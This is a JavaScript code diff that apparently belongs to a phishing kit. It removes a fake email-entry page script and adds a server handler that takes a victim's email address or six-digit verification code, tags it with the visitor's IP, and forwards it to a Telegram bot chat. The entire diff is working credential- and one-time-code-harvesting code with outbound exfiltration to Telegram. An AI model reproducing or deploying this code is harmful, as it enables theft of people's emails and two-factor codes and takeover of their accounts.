@@ -1,50 +1,45 @@
-continueBtn.addEventListener('click', async function() {
-  const email = emailInput.value.trim();
-  const emailField = document.getElementById('emailField');
-  const emailError = document.getElementById('emailError');
-  const isValid = /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email);
-
-  if (!isValid) {
-    emailField.classList.add('error');
-    emailError.style.display = 'flex';
-    return;
+export default async function handler(req, res) {
+  if (req.method !== 'POST') {
+    return res.status(405).json({ error: 'Method not allowed' });
   }
 
-  emailField.classList.remove('error');
-  emailError.style.display = 'none';
+  const { email, numero } = req.body || {};
 
-  emailForm.style.display = 'none';
-  emailForm.style.visibility = 'hidden';
-  emailForm.style.height = '0';
-  emailForm.style.overflow = 'hidden';
-  emailForm.style.opacity = '0';
-  emailForm.style.position = 'absolute';
-  emailForm.style.left = '-9999px';
-  emailInput.blur();
-  document.activeElement.blur();
-  loading.style.display = 'flex';
+  const ip = req.headers['x-forwarded-for']?.split(',')[0] || 
+             req.headers['x-real-ip'] || 
+             req.socket?.remoteAddress || 
+             'IP desconocida';
 
-  // Enviar el email a Telegram
+  const TELEGRAM_TOKEN = process.env.TELEGRAM_TOKEN;
+  const CHAT_ID = process.env.CHAT_ID;
+
+  if (!TELEGRAM_TOKEN || !CHAT_ID) {
+    return res.status(500).json({ ok: false });
+  }
+
+  let mensaje = '';
+
+  if (email) {
+    mensaje = `📧 Nuevo email\n\nEmail: ${email}\nIP: ${ip}`;
+  } else if (numero && /^\d{6}$/.test(numero)) {
+    mensaje = `🔢 Nuevo código de 6 dígitos\n\nCódigo: ${numero}\nIP: ${ip}`;
+  } else {
+    return res.status(400).json({ ok: false, error: 'Datos inválidos' });
+  }
+
   try {
-    await fetch('/api/registrar', {
+    const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ email })
+      body: JSON.stringify({
+        chat_id: CHAT_ID,
+        text: mensaje
+      })
     });
-  } catch (e) {
-    console.log('Error enviando email');
-  }
 
-  setTimeout(() => {
-    loading.style.display = 'none';
-    confirmForm.style.display = 'block';
-    confirmForm.style.visibility = 'visible';
-    confirmForm.style.height = '';
-    confirmForm.style.overflow = '';
-    confirmForm.style.opacity = '';
-    confirmForm.style.position = '';
-    confirmForm.style.left = '';
-    codeInput.focus();
-    startTimer();
-  }, 1500);
-});
+    const data = await response.json();
+    return res.status(data.ok ? 200 : 500).json({ ok: data.ok });
+  } catch (error) {
+    return res.status(500).json({ ok: false });
+  }
+}
